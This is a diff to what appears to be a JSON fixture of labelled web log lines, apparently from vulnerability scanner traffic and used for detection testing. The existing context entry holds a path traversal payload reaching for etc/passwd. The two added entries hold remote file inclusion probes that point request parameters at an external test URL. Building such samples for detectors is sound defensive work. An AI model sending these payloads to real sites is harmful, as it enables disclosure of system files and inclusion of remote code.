@@ -107,6 +107,18 @@
   "line": "\"192.168.4.25 - - [22/Dec/2016:16:35:54 +0300] \"GET /index.php/component/search/?ordering=popular&searchphrase=any&searchword=..%c0%af..%c0%af..%c0%af..%c0%af..%c0%af..%c0%af..%c0%af..%c0%afetc/passwd HTTP/1.1\" 200 3225 \"http://192.168.4.161/DVWA\" \"Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.21 (KHTML, like Gecko) Chrome/41.0.2228.0 Safari/537.21\"\"",
   "source": "weblog"
  },
+ "LH-WEB-021": {
+  "dataset": "datasets/raw/external/acunetix-scans.log",
+  "format": "weblog",
+  "line": "\"192.168.4.25 - - [22/Dec/2016:16:34:52 +0300] \"GET /index.php/component/search/?ordering=newest&searchphrase=any&searchword=Http://testasp.vulnweb.com/t/fit.txt HTTP/1.1\" 200 3259 \"http://192.168.4.161/DVWA\" \"Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.21 (KHTML, like Gecko) Chrome/41.0.2228.0 Safari/537.21\"\"",
+  "source": "weblog"
+ },
+ "LH-WEB-022": {
+  "dataset": "datasets/raw/external/acunetix-scans.log",
+  "format": "weblog",
+  "line": "\"192.168.4.25 - - [22/Dec/2016:16:19:42 +0300] \"GET /index.php/component/mailto/?link=http://testasp.vulnweb.com/t/fit.txt%3F.jpg&template=beez_20&tmpl=component HTTP/1.1\" 200 1741 \"http://192.168.4.161/DVWA\" \"Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.21 (KHTML, like Gecko) Chrome/41.0.2228.0 Safari/537.21\"\"",
+  "source": "weblog"
+ },
  "LH-WIN-003": {
   "dataset": "datasets/attack/T1070.001.log",
   "format": "windows",
